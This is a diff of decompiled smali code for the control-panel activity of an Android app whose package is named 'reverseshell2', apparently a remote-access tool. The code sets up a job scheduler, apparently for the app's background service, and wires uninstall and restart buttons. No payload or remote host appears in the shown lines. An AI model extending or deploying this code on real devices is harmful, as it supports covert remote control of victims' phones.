@@ -16,82 +16,56 @@
 
 # virtual methods
 .method protected onCreate(Landroid/os/Bundle;)V
-    .locals 4
-    .param p1, "savedInstanceState"    # Landroid/os/Bundle;
+    .locals 1
 
     .line 16
     invoke-super {p0, p1}, Landroidx/appcompat/app/AppCompatActivity;->onCreate(Landroid/os/Bundle;)V
 
     .line 17
-    const v0, 0x7f09001c
+    sget p1, Lcom/example/reverseshell2/R$layout;->activity_control_panel:I
 
-    invoke-virtual {p0, v0}, Lcom/example/reverseshell2/controlPanel;->setContentView(I)V
-
-    .line 18
-    move-object v0, p0
+    invoke-virtual {p0, p1}, Lcom/example/reverseshell2/controlPanel;->setContentView(I)V
 
     .line 20
-    .local v0, "activity":Landroid/app/Activity;
-    sget v1, Landroid/os/Build$VERSION;->SDK_INT:I
-
-    const/16 v2, 0x15
-
-    if-lt v1, v2, :cond_0
-
-    .line 21
-    new-instance v1, Lcom/example/reverseshell2/functions;
-
-    invoke-direct {v1, v0}, Lcom/example/reverseshell2/functions;-><init>(Landroid/app/Activity;)V
+    new-instance p1, Lcom/example/reverseshell2/functions;
 
     invoke-virtual {p0}, Lcom/example/reverseshell2/controlPanel;->getApplicationContext()Landroid/content/Context;
 
-    move-result-object v2
+    move-result-object v0
 
-    invoke-virtual {v1, v2}, Lcom/example/reverseshell2/functions;->jobScheduler(Landroid/content/Context;)V
-
-    goto :goto_0
-
-    .line 23
-    :cond_0
-    new-instance v1, Landroid/content/Intent;
+    invoke-direct {p1, v0}, Lcom/example/reverseshell2/functions;-><init>(Landroid/content/Context;)V
 
     invoke-virtual {p0}, Lcom/example/reverseshell2/controlPanel;->getApplicationContext()Landroid/content/Context;
 
-    move-result-object v2
+    move-result-object v0
 
-    const-class v3, Lcom/example/reverseshell2/mainService;
+    invoke-virtual {p1, v0}, Lcom/example/reverseshell2/functions;->jobScheduler(Landroid/content/Context;)V
 
-    invoke-direct {v1, v2, v3}, Landroid/content/Intent;-><init>(Landroid/content/Context;Ljava/lang/Class;)V
+    .line 22
+    sget p1, Lcom/example/reverseshell2/R$id;->uninstall:I
 
-    invoke-virtual {v0, v1}, Landroid/app/Activity;->startService(Landroid/content/Intent;)Landroid/content/ComponentName;
+    invoke-virtual {p0, p1}, Lcom/example/reverseshell2/controlPanel;->findViewById(I)Landroid/view/View;
 
-    .line 27
-    :goto_0
-    const v1, 0x7f070090
+    move-result-object p1
 
-    invoke-virtual {p0, v1}, Lcom/example/reverseshell2/controlPanel;->findViewById(I)Landroid/view/View;
+    new-instance v0, Lcom/example/reverseshell2/controlPanel$1;
 
-    move-result-object v1
+    invoke-direct {v0, p0}, Lcom/example/reverseshell2/controlPanel$1;-><init>(Lcom/example/reverseshell2/controlPanel;)V
 
-    new-instance v2, Lcom/example/reverseshell2/controlPanel$1;
+    invoke-virtual {p1, v0}, Landroid/view/View;->setOnClickListener(Landroid/view/View$OnClickListener;)V
 
-    invoke-direct {v2, p0}, Lcom/example/reverseshell2/controlPanel$1;-><init>(Lcom/example/reverseshell2/controlPanel;)V
+    .line 33
+    sget p1, Lcom/example/reverseshell2/R$id;->restart:I
 
-    invoke-virtual {v1, v2}, Landroid/view/View;->setOnClickListener(Landroid/view/View$OnClickListener;)V
+    invoke-virtual {p0, p1}, Lcom/example/reverseshell2/controlPanel;->findViewById(I)Landroid/view/View;
 
-    .line 38
-    const v1, 0x7f07005e
+    move-result-object p1
 
-    invoke-virtual {p0, v1}, Lcom/example/reverseshell2/controlPanel;->findViewById(I)Landroid/view/View;
+    new-instance v0, Lcom/example/reverseshell2/controlPanel$2;
 
-    move-result-object v1
+    invoke-direct {v0, p0}, Lcom/example/reverseshell2/controlPanel$2;-><init>(Lcom/example/reverseshell2/controlPanel;)V
 
-    new-instance v2, Lcom/example/reverseshell2/controlPanel$2;
+    invoke-virtual {p1, v0}, Landroid/view/View;->setOnClickListener(Landroid/view/View$OnClickListener;)V
 
-    invoke-direct {v2, p0, v0}, Lcom/example/reverseshell2/controlPanel$2;-><init>(Lcom/example/reverseshell2/controlPanel;Landroid/app/Activity;)V
-
-    invoke-virtual {v1, v2}, Landroid/view/View;->setOnClickListener(Landroid/view/View$OnClickListener;)V
-
-    .line 51
     return-void
 .end method
